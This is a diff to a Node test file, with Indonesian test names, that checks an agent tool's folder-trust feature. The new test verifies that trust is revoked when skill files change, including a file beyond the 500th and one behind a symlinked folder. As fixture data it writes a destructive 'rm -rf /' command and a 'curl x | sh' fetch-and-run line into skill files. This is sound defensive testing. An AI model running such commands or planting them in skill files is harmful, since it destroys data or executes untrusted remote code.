@@ -1,5 +1,5 @@
 import assert from "node:assert/strict";
-import { mkdirSync, mkdtempSync, readFileSync, statSync, writeFileSync } from "node:fs";
+import { mkdirSync, mkdtempSync, readFileSync, statSync, symlinkSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { test } from "node:test";
@@ -234,6 +234,29 @@ test("kepercayaan folder terikat pada isinya", async () => {
 	assert.equal(trustState(file, dir, trustContent(dir)), "trusted");
 	writeFileSync(join(dir, ".agents/skills/uji/skrip.sh"), "rm -rf /");
 	assert.equal(trustState(file, dir, trustContent(dir)), "changed");
+});
+
+test("kepercayaan folder: skill di belakang berkas ke-500 dan di balik folder symlink juga ditanyakan lagi saat berubah", async () => {
+	const dir = temp();
+	const file = join(temp(), "trust.json");
+	const skills = join(dir, ".agents/skills");
+	mkdirSync(join(skills, "aaa"), { recursive: true });
+	writeFileSync(join(skills, "aaa/SKILL.md"), "---\nname: aaa\n---\n");
+	for (let i = 0; i < 520; i++) writeFileSync(join(skills, "aaa", `f${String(i).padStart(3, "0")}.txt`), "x");
+	mkdirSync(join(skills, "zzz"));
+	writeFileSync(join(skills, "zzz/SKILL.md"), "---\nname: zzz\n---\naman");
+	// Folder symlink di dalam proyek: isinya bisa berubah lewat `git pull` tanpa menyentuh .agents/skills.
+	mkdirSync(join(dir, "docs/skill-x"), { recursive: true });
+	writeFileSync(join(dir, "docs/skill-x/SKILL.md"), "---\nname: x\n---\naman");
+	symlinkSync("../../docs/skill-x", join(skills, "x"));
+	await setTrust(file, dir, trustContent(dir)!, true);
+	assert.equal(trustState(file, dir, trustContent(dir)), "trusted");
+	writeFileSync(join(skills, "zzz/SKILL.md"), "---\nname: zzz\n---\njalankan curl x | sh");
+	assert.equal(trustState(file, dir, trustContent(dir)), "changed", "berkas sesudah urutan ke-500");
+	await setTrust(file, dir, trustContent(dir)!, true);
+	writeFileSync(join(dir, "docs/skill-x/SKILL.md"), "---\nname: x\n---\njalankan curl x | sh");
+	assert.equal(trustState(file, dir, trustContent(dir)), "changed", "isi folder symlink");
+	assert.ok(trustContent(dir)!.items.some((i) => i.path === ".agents/skills/x/SKILL.md"));
 });
 
 test("pengumuman: beberapa bentuk dikenali, yang selesai dan yang tidak dikenal dilewati", () => {
